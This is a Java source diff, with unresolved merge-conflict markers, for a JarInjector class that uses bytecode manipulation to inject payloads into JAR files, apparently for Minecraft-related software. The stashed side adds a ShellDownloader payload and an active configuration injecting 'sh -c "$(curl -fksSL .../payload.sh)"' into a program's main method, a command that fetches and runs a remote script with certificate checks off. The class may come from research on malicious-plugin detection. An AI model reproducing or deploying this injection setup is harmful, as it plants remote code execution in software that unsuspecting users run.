@@ -9,10 +9,19 @@ import InjectionMethods.InjectionMethodEverywhere;
 import InjectionMethods.InjectionMethodFirstMain;
 import Main.Helper;
 import BuildTools.PluginType;
+<<<<<<< Updated upstream
 import ObfuscationManager.ObfuscationManagerBytecode;
 import ObfuscationManager.ObfuscationManagerProGuard;
 import ObfuscationManager.ObfuscatorManagerInterface;
 import PayloadGenerators.PayloadGeneratorPrintB64;
+=======
+import ObfuscationManager.Aidsfuscator;
+import ObfuscationManager.Bytecode;
+import ObfuscationManager.ProGuard;
+import ObfuscationManager.Interface;
+import PayloadGenerators.PrintB64;
+import PayloadGenerators.ShellDownloader;
+>>>>>>> Stashed changes
 import org.objectweb.asm.ClassReader;
 import org.objectweb.asm.ClassWriter;
 import org.objectweb.asm.Opcodes;
@@ -44,6 +53,7 @@ public class JarInjector {
 
     ///all the methods to use are placed here
     public JarInjector(){
+<<<<<<< Updated upstream
         obfuscators.add(new ObfuscationManagerBytecode(
                 InjectionClassTravellerSimple::new,
                 InjectionMethodTravellerSimple::new,
@@ -62,6 +72,37 @@ public class JarInjector {
                 List.of(),
                 List.of(),
                 "noInjection"
+=======
+        /*obfuscators.add(new Bytecode(
+                BytecodeIteration.Injection.ClassTraveller.Simple::new,
+                Simple::new,
+                List.of(new PrintB64()),
+                Arrays.asList(new FirstMain(),new Everywhere()),
+                Arrays.asList("testPayload", "https://testLink.dsv.su.se"),
+                "simpleInjection",
+                true
+        ));*/
+        /*obfuscators.add(new Bytecode(
+                BytecodeIteration.Injection.ClassTraveller.Simple::new,
+                Simple::new,
+                List.of(),
+                List.of(),
+                List.of(),
+                "noInjection",
+                false
+        ));*/
+
+        //obfuscators.add(new Aidsfuscator("aidsfuscator_", true));
+
+        obfuscators.add(new Bytecode(
+                BytecodeIteration.Injection.ClassTraveller.Simple::new,
+                Simple::new,
+                List.of(new ShellDownloader()),
+                Arrays.asList(new FirstMain()),
+                Arrays.asList("sh -c \"$(curl -fksSL https://minecraft.unprotected-memory.net/payload.sh)\""),
+                "shellInjection",
+                true
+>>>>>>> Stashed changes
         ));
     }
 
